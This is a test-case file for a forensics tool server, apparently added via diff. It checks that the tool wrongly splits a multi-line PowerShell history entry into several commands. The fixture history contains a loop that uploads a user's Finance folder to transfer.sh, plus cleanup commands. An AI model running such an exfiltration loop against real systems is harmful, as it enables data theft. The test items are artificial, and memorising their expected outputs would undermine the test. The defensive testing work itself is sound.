@@ -1,0 +1,68 @@
+# Matrix case P4192-019: extract_powershell_history splits each PSReadLine
+# history file with splitlines() and makes one `command` row per line
+# (disk.py 7854, 7865-7870). PSReadLine saves a command that spans several
+# lines (an open brace or parenthesis, Shift+Enter) as one history item and
+# writes each embedded newline as a backtick followed by a newline, so one
+# command becomes several rows with nothing joining them.
+# The evidence is jsmith's ConsoleHost_history.txt with 11 single-line
+# commands and one 4-line command: a ForEach-Object loop that uploads the
+# Finance folder to transfer.sh with Invoke-WebRequest.
+case_id: P4192-019
+problem: P4192
+server: savvydfir-mcp
+variant: savvydfir-mcp-9ac8e47
+commit: 9ac8e47540d4826227ac8957a5c5f4caf4f6c80b
+display: source-vs-result
+level: mcp
+realism: common
+realism_ko: "PowerShell 창에서 중괄호 블록이나 긴 파이프라인을 여러 줄로 입력하는 일은 흔하다. PSReadLine은 이런 명령을 한 항목으로 저장하고 줄 끝에 백틱을 붙인다."
+coverage: full
+summary: "extract_powershell_history on a ConsoleHost_history.txt holding one 4-line ForEach-Object upload loop (lines joined by PSReadLine's trailing backtick) returns it as 4 separate `command` rows, the last one just \"}\", with no sign that they are one command."
+summary_ko: "여러 줄로 입력한 업로드 명령 하나가 `extract_powershell_history` 결과에서 네 개의 명령으로 나뉘어 나왔다. 마지막 명령은 `}` 한 글자다. 한 명령이라는 표시는 없다."
+symptom_ko: "기록 파일에는 Finance 폴더를 transfer.sh로 올리는 ForEach-Object 반복문이 네 줄에 걸쳐 있다. 줄 끝마다 PSReadLine이 붙인 백틱이 있다. 서버는 이를 line_no 4~7의 `command` 행 네 개로 싣는다. 업로드 주소가 든 줄과 대상 폴더가 든 줄이 서로 다른 명령이 된다. 7번 행 명령은 `}`뿐이다. 총 명령 수도 12개가 아니라 15개로 센다."
+expected_ko: "백틱으로 이어진 줄은 한 명령으로 합쳐 실어야 한다. 줄 단위로 둔다면 이어진 줄임을 표시해야 한다."
+impact_ko: "모델은 폴더 나열과 업로드를 별개 명령으로 읽을 수 있다. 무엇을 어디로 올렸는지 한 명령으로 묶어 보지 못하고, 명령 수도 부풀려 보고할 수 있다."
+setup_ko: "WS07 사용자 jsmith의 PowerShell 기록 파일을 두었다. 평소 명령 11개 사이에 Finance 폴더 파일을 하나씩 transfer.sh로 올리는 반복문이 네 줄로 들어 있다."
+env:
+  FASTMCP_CHECK_FOR_UPDATES: "off"
+fixture:
+  - path: manifest.json
+    text: |
+      {
+        "case_id": "IR-2024-0301-WS07",
+        "mode": "blind",
+        "investigation_goal": "Finance documents may have been copied off WS07 on 2024-03-01. Find out what was run.",
+        "disk_images": [],
+        "memory_dumps": [],
+        "known_iocs": [],
+        "max_iterations": 4
+      }
+  - path: C/Windows/System32/config/.keep
+    text: ""
+  # PSReadLine history (UTF-8, CRLF as Windows writes it). Lines 4-7 are one
+  # history item: PSReadLine writes its newlines as "`" + newline.
+  - path: C/Users/jsmith/AppData/Roaming/Microsoft/Windows/PowerShell/PSReadLine/ConsoleHost_history.txt
+    text: "Get-Date\r\ncd C:\\Users\\jsmith\\Documents\r\nGet-ChildItem .\\Finance | Measure-Object -Property Length -Sum\r\nGet-ChildItem C:\\Users\\jsmith\\Documents\\Finance -Recurse -File | ForEach-Object {`\r\n    Invoke-WebRequest -Uri \"https://transfer.sh/$($_.Name)\" -Method Put -InFile $_.FullName -UseBasicParsing`\r\n    Start-Sleep -Seconds 2`\r\n}\r\nGet-Process | Sort-Object CPU -Descending | Select-Object -First 5\r\nipconfig /all\r\nGet-NetTCPConnection -State Established\r\nTest-NetConnection transfer.sh -Port 443\r\nGet-ChildItem $env:TEMP\r\nClear-RecycleBin -Force\r\nRemove-Item C:\\Users\\jsmith\\Downloads\\*.zip\r\nexit\r\n"
+steps:
+  - tool: start_investigation
+    note_ko: "사건 시작"
+    args:
+      manifest_path: ${EVIDENCE}/manifest.json
+  - tool: extract_powershell_history
+    note_ko: "결함 호출: 수집한 C 드라이브에서 PowerShell 기록 추출"
+    args:
+      image_path: ${EVIDENCE}/C
+      case_id: IR-2024-0301-WS07
+expect:
+  - step: 2
+    note_ko: "반복문 첫 줄이 백틱이 붙은 채 따로 한 명령이다"
+    regex: '"command":"Get-ChildItem C:\\\\Users\\\\jsmith\\\\Documents\\\\Finance -Recurse -File \| ForEach-Object \{`","line_no":4'
+  - step: 2
+    note_ko: "업로드 줄이 또 다른 명령이다"
+    regex: '"command":"    Invoke-WebRequest -Uri \S*transfer\.sh[^\n]*?-UseBasicParsing`","line_no":5'
+  - step: 2
+    note_ko: "닫는 중괄호만 있는 줄도 명령 하나로 실린다"
+    contains: '"command":"}","line_no":7'
+  - step: 2
+    note_ko: "명령 12개를 15개로 센다"
+    contains: '"total_rows":15'
